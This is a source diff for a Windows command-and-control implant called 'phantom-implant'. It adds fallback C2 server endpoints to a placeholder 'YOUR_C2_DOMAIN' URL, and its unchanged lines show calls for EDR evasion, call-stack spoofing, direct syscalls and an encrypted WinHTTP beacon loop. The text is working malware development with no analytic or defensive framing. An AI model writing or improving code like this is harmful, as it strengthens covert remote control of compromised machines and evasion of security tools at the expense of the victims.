@@ -34,6 +34,10 @@ static const DWORD g_dwServerPubKeyDerLen = 294;
 #ifndef C2_SERVER_URL
 #define C2_SERVER_URL   "https://YOUR_C2_DOMAIN"
 #endif
+// Optional extra failover endpoints (comma-separated) appended after C2_SERVER_URL
+#ifndef C2_FALLBACK_URLS
+#define C2_FALLBACK_URLS ""
+#endif
 #define C2_SLEEP_MS     10000
 #define C2_JITTER_PCT   20
 #define C2_KILL_DATE    ""
@@ -49,7 +53,8 @@ __attribute__((used)) static const char g_ImplantBuildID[] = "phantom-implant " 
 // =============================================
 static VOID BuildConfig(PIMPLANT_CONFIG pConfig) {
     memset(pConfig, 0, sizeof(IMPLANT_CONFIG));
-    strcpy(pConfig->szServerURL, C2_SERVER_URL);
+    snprintf(pConfig->szServerURL, sizeof(pConfig->szServerURL), "%s%s%s",
+             C2_SERVER_URL, C2_FALLBACK_URLS[0] ? "," : "", C2_FALLBACK_URLS);
     pConfig->dwSleepMs = C2_SLEEP_MS;
     pConfig->dwJitterPct = C2_JITTER_PCT;
     memcpy(pConfig->bServerPubKey, g_ServerPubKeyDer, g_dwServerPubKeyDerLen);
@@ -173,11 +178,11 @@ static BOOL TestEvasion(VOID) {
 }
 
 static BOOL TestC2(VOID) {
+    IMPLANT_CONFIG config; BuildConfig(&config);
     printf("\n[*] Phase 3: C2 Transport\n");
-    printf("    [*] Server: %s\n", C2_SERVER_URL);
+    printf("    [*] Endpoints: %s\n", config.szServerURL);
     printf("    [+] Server RSA public key: %lu bytes (DER embedded)\n", g_dwServerPubKeyDerLen);
 
-    IMPLANT_CONFIG config; BuildConfig(&config);
     if (!TransportInit(&config)) { printf("    [-] TransportInit failed\n"); return FALSE; }
     printf("    [+] WinHTTP session established\n");
 
@@ -206,15 +211,15 @@ int main(int argc, char* argv[]) {
 
     // --loop: skip test harness, go straight to C2 loop
     if (argc > 1 && strcmp(argv[1], "--loop") == 0) {
+        IMPLANT_CONFIG config; BuildConfig(&config);
         printf("  [*] Skipping tests, entering C2 loop...\n");
-        printf("  [*] Server: %s\n", C2_SERVER_URL);
+        printf("  [*] Endpoints: %s\n", config.szServerURL);
         printf("============================================\n\n");
         InitializeNtSyscalls();
         ImplantHeapInit();
         RunAllEvasion();
         InitCallStackSpoofing();
         DetectEdr();
-        IMPLANT_CONFIG config; BuildConfig(&config);
         ImplantMain(&config);
         return 0;
     }
